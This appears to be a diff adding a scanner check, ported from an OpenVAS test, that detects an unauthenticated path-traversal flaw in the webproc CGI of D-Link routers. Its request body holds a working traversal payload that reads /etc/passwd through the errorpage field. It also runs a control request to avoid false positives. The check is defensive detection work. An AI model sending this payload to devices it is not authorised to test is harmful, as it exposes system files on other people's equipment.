@@ -1,0 +1,106 @@
+# D-Link DSL/DIR/DAP devices: /cgi-bin/webproc errorpage file disclosure (no CVE)
+#
+# The webproc CGI of the web interface of several D-Link devices (DSL-2877AL firmware ME_1.08 and others) reads the
+# file named by the "errorpage" form field of its login request without restricting it, so a traversal value returns
+# any file readable by the web server account (a NUL byte ends the forced suffix).
+#
+# Detection (QoD 75, read-only): POST /cgi-bin/webproc with getpage=html/index.html, errorpage=../ x12 + etc/passwd
+# + %00 and the login form fields of the vendor request must return 200 with a passwd listing (root:...:0:0).
+# Control: the same POST for a random absent file must not return one, so servers that answer every request with the
+# same content are not reported (fail-closed).
+#
+# Ported from OpenVAS/Greenbone NVT 2018/dlink/gb_dlink_dsl_xss_n_path_trav_vuln.nasl (GPL-2.0-only)
+# (the NVT body is the source of this check); improvement: absent-file control, no prior detection plugin needed.
+uid: 26684eed-cece-4dfe-b8ae-def301feae27
+name: "D-Link devices webproc errorpage file disclosure"
+description: |
+  The webproc CGI of several D-Link DSL, DIR and DAP devices returns the content of any file named in the errorpage
+  field of its login request, without authentication.
+
+  This check posts the login form with errorpage set to a traversal path to /etc/passwd and reports the device when
+  the 200 reply carries a passwd listing. A POST for a random absent file must not return one. The requests only
+  read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [d-link, webproc, file-disclosure, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/"
+  # OpenVAS/Greenbone NASL 2018/dlink/gb_dlink_dsl_xss_n_path_trav_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: read
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/cgi-bin/webproc"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "getpage=html%2Findex.html&errorpage=../../../../../../../../../../../../etc/passwd%00&var%3Amenu=setup&var%3Apage=wizard&var%3Alogin=true&obj-action=auth&%3Ausername=admin"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: pw
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(pw.body) == "string" { pw.body } else { "" };
+      #{ ok: pw.status == 200 && ereg("root:.*:0:0", b) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/cgi-bin/webproc"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "getpage=html%2Findex.html&errorpage=../../../../../../../../../../../../{{g.ctl}}%00&var%3Amenu=setup&var%3Apage=wizard&var%3Alogin=true&obj-action=auth&%3Ausername=admin"
+    condition: "m.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:0", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "D-Link webproc errorpage file disclosure"
+        description: "A login POST to /cgi-bin/webproc with a traversal path in errorpage returned the content of /etc/passwd without authentication, while a random absent file did not. Any file readable by the web server can be disclosed."
+        remediation: "Update the device firmware, restrict access to the web interface to trusted hosts, and do not expose it to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /cgi-bin/webproc with errorpage set to a traversal path to /etc/passwd on port {{port}} returned a passwd listing; a random absent file did not"
+      stop: true
